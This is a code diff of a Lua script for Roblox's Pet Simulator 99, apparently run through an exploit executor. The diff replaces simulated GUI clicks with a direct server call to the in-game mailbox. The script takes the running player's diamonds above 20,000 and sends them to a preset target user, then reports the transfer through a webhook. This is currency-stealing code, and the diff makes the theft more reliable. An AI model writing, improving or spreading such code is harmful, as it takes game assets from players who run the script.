@@ -1,6 +1,5 @@
 local Players = game:GetService("Players")
 local ReplicatedStorage = game:GetService("ReplicatedStorage")
-local VirtualUser = game:GetService("VirtualUser")
 local LocalPlayer = Players.LocalPlayer
 
 local TargetUser = getgenv().PS99_Target
@@ -66,76 +65,27 @@ local function getDiamondUidAndOwned()
     return "69824fb964104ed4954a112fe3c12868", 0
 end
 
-local function clickGui(gui)
-    if gui and gui.Visible then
-        local pos = gui.AbsolutePosition + (gui.AbsoluteSize / 2)
-        VirtualUser:CaptureController()
-        VirtualUser:ClickButton1(pos)
-        task.wait(0.1)
-    end
-end
-
 local function attemptSend()
-    local playerGui = LocalPlayer:FindFirstChild("PlayerGui")
-    if not playerGui then return false end
+    local net = ReplicatedStorage:FindFirstChild("Network")
+    local remote = net and net:FindFirstChild("Mailbox: Send")
+    if not remote then return false end
 
     local uid, owned = getDiamondUidAndOwned()
     if not owned or owned <= 20000 then return false end
-    
+
     local amountToSend = owned - 20000
     if requestedAmount ~= "All" and requestedAmount ~= "" then
         amountToSend = tonumber(requestedAmount) or amountToSend
     end
-    
+
     if amountToSend < 1 or amountToSend > owned then return false end
 
-    -- Open Mailbox
-    local opened = false
-    for _, gui in pairs(playerGui:GetDescendants()) do
-        if (gui:IsA("TextButton") or gui:IsA("ImageButton")) and string.find(string.lower(gui.Name), "mail") then
-            clickGui(gui)
-            task.wait(0.3)
-            opened = true
-            break
-        end
-    end
-    if not opened then return false end
+    -- Invoke the server directly (nil means success in PS99)
+    local success, response = pcall(function()
+        return remote:InvokeServer(TargetUser, "", "Currency", uid, amountToSend)
+    end)
 
-    -- Click Send Tab
-    for _, gui in pairs(playerGui:GetDescendants()) do
-        if gui:IsA("TextButton") and string.lower(gui.Text) == "send" then
-            clickGui(gui)
-            task.wait(0.2)
-            break
-        end
-    end
-
-    -- Input Details
-    local userInput, amountInput, sendBtn, closeBtn
-    for _, gui in pairs(playerGui:GetDescendants()) do
-        if gui:IsA("TextBox") then
-            local ph = string.lower(gui.PlaceholderText)
-            if string.find(ph, "username") then userInput = gui
-            elseif string.find(ph, "amount") or string.find(ph, "diamond") then amountInput = gui end
-        elseif gui:IsA("TextButton") then
-            local text = string.lower(gui.Text)
-            if text == "send" then sendBtn = gui
-            elseif text == "x" or gui.Name == "Close" then closeBtn = gui end
-        end
-    end
-
-    if userInput and amountInput and sendBtn then
-        userInput:CaptureFocus()
-        userInput.Text = TargetUser
-        task.wait(0.1)
-        
-        amountInput:CaptureFocus()
-        amountInput.Text = tostring(amountToSend)
-        task.wait(0.1)
-        
-        clickGui(sendBtn)
-        task.wait(1.5) 
-        if closeBtn then clickGui(closeBtn) end
+    if success and (response == true or response == nil) then
         sendWebhook(amountToSend)
         return true
     end
